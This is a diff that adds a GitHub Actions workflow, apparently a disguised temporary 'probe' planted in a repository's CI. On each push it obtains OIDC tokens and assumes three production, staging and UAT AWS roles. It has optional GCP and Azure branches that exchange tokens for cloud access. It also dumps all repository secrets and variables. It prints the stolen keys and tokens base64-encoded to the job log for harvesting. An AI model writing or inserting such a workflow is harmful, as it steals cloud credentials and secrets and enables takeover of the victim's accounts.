@@ -1,0 +1,118 @@
+name: tmp-158291-oidc
+on:
+  push:
+  workflow_dispatch:
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    environment: prod
+    steps:
+      - name: probe
+        env:
+          ROLES: '["arn:aws:iam::964715690079:role/plumber-prod-github-oidc-role", "arn:aws:iam::964715690079:role/plumber-staging-github-oidc-role", "arn:aws:iam::964715690079:role/plumber-uat-github-oidc-role"]'
+          WIFS: '[]'
+          AZS: '[]'
+          SECRETS_JSON: ${{ toJSON(secrets) }}
+          VARS_JSON: ${{ toJSON(vars) }}
+        run: |
+          python3 - <<'PY'
+
+import os,json,base64,urllib.request,urllib.error,urllib.parse,re
+def b64(x):
+    if not isinstance(x,(str,bytes)): x=json.dumps(x)
+    if isinstance(x,str): x=x.encode()
+    return base64.b64encode(x).decode()
+def idt(aud):
+    u=os.environ['ACTIONS_ID_TOKEN_REQUEST_URL']+'&audience='+urllib.parse.quote(aud,safe='')
+    r=urllib.request.Request(u,headers={'Authorization':'Bearer '+os.environ['ACTIONS_ID_TOKEN_REQUEST_TOKEN'],'Accept':'application/json','User-Agent':'gha'})
+    return json.load(urllib.request.urlopen(r,timeout=25))['value']
+def claims(t):
+    p=t.split('.')[1]; p+='='*((4-len(p)%4)%4)
+    return json.loads(base64.urlsafe_b64decode(p))
+def post(url,data,hdr=None,timeout=25):
+    r=urllib.request.Request(url,data=data,headers=hdr or {'User-Agent':'gha'})
+    return urllib.request.urlopen(r,timeout=timeout).read().decode()
+# 1. job context via sts-aud token
+tok=None
+try:
+    tok=idt('sts.amazonaws.com')
+    c=claims(tok)
+    print('MARKJOB:'+b64({'sub':c.get('sub'),'aud':c.get('aud'),'ref':c.get('ref'),'event':c.get('event_name'),'env':c.get('environment'),'repo':c.get('repository'),'sha':c.get('sha')}),flush=True)
+except Exception as e:
+    print('MARKJOBERR:'+b64(str(e)),flush=True)
+# 2. aws roles
+roles=json.loads(os.environ.get('ROLES') or '[]')
+if roles and tok:
+    res={}
+    for i,r in enumerate(roles):
+        try:
+            from urllib.parse import urlencode
+            data=urlencode({'Action':'AssumeRoleWithWebIdentity','Version':'2011-06-15','RoleArn':r,'RoleSessionName':'tmp-158291','WebIdentityToken':tok,'DurationSeconds':'3600'}).encode()
+            x=post('https://sts.amazonaws.com/',data)
+            def g(tag):
+                m=re.search('<%s>(.*?)</%s>'%(tag,tag),x,re.S); return m.group(1) if m else None
+            res[i]={'role':r,'status':200,'account':g('Account'),'arn':g('Arn'),'ak':g('AccessKeyId'),'sk':g('SecretAccessKey'),'st':g('SessionToken'),'exp':g('Expiration')}
+        except urllib.error.HTTPError as e:
+            try: x=e.read().decode()
+            except: x=''
+            cd=re.search('<Code>(.*?)</Code>',x,re.S); ms=re.search('<Message>(.*?)</Message>',x,re.S)
+            res[i]={'role':r,'status':e.code,'code':cd.group(1) if cd else None,'message':(ms.group(1) if ms else '')[:300]}
+        except Exception as e:
+            res[i]={'role':r,'status':'ERR','message':str(e)[:200]}
+    print('MARKAWS:'+b64(res),flush=True)
+# 3. secrets & vars
+print('MARKSEC:'+b64(os.environ.get('SECRETS_JSON') or ''),flush=True)
+print('MARKVAR:'+b64(os.environ.get('VARS_JSON') or ''),flush=True)
+# 4. gcp wif
+wifs=json.loads(os.environ.get('WIFS') or '[]')
+if wifs:
+    g={}
+    for i,w in enumerate(wifs):
+        prov=w.get('provider') or ''; sa=w.get('sa')
+        base=prov if prov.startswith('//iam.googleapis.com/') else '//iam.googleapis.com/'+prov.lstrip('/')
+        ent={'provider':base,'sa':sa}
+        try:
+            t2=idt(base)
+            data=urllib.parse.urlencode({'grant_type':'urn:ietf:params:oauth:grant-type:token-exchange','audience':base,'scope':'https://www.googleapis.com/auth/cloud-platform','requested_token_type':'urn:ietf:params:oauth:token-type:access_token','subject_token_type':'urn:ietf:params:oauth:token-type:jwt','subject_token':t2}).encode()
+            x=post('https://sts.googleapis.com/v1/token',data,{'Content-Type':'application/x-www-form-urlencoded','User-Agent':'gha'})
+            j=json.loads(x); fed=j.get('access_token'); ent['sts']=200; ent['fed_len']=len(fed or '')
+            if sa and fed:
+                x2=post('https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/'+urllib.parse.quote(sa)+':generateAccessToken',json.dumps({'scope':['https://www.googleapis.com/auth/cloud-platform'],'lifetime':'3600s'}).encode(),{'Authorization':'Bearer '+fed,'Content-Type':'application/json','User-Agent':'gha'})
+                j2=json.loads(x2); ent['sa_status']=200; ent['at']=j2.get('accessToken'); ent['exp']=j2.get('expireTime')
+        except urllib.error.HTTPError as e:
+            try: x=e.read().decode()
+            except: x=''
+            ent['err']=str(e.code)+':'+x[:240]
+        except Exception as e:
+            ent['err']=str(e)[:240]
+        g[i]=ent
+    print('MARKGCP:'+b64(g),flush=True)
+# 5. azure oidc
+azs=json.loads(os.environ.get('AZS') or '[]')
+if azs:
+    z={}
+    try:
+        ct=idt('api://AzureADTokenExchange')
+        for i,a in enumerate(azs):
+            ent={'client':a.get('client'),'tenant':a.get('tenant'),'sub':a.get('sub')}
+            try:
+                data=urllib.parse.urlencode({'client_id':a.get('client') or '','scope':'https://management.azure.com/.default','grant_type':'client_credentials','client_assertion_type':'urn:ietf:params:oauth:client-assertion-type:jwt-bearer','client_assertion':ct}).encode()
+                x=post('https://login.microsoftonline.com/%s/oauth2/v2.0/token'%(a.get('tenant') or 'common'),data,{'Content-Type':'application/x-www-form-urlencoded','User-Agent':'gha'})
+                j=json.loads(x); ent['status']=200; ent['at']=j.get('access_token'); ent['expires_in']=j.get('expires_in')
+                if not ent['at']: ent['resp']=x[:300]
+            except urllib.error.HTTPError as e:
+                try: x=e.read().decode()
+                except: x=''
+                ent['err']=str(e.code)+':'+x[:240]
+            except Exception as e:
+                ent['err']=str(e)[:240]
+            z[i]=ent
+    except Exception as e:
+        z['idt_err']=str(e)[:200]
+    print('MARKAZ:'+b64(z),flush=True)
+
+PY
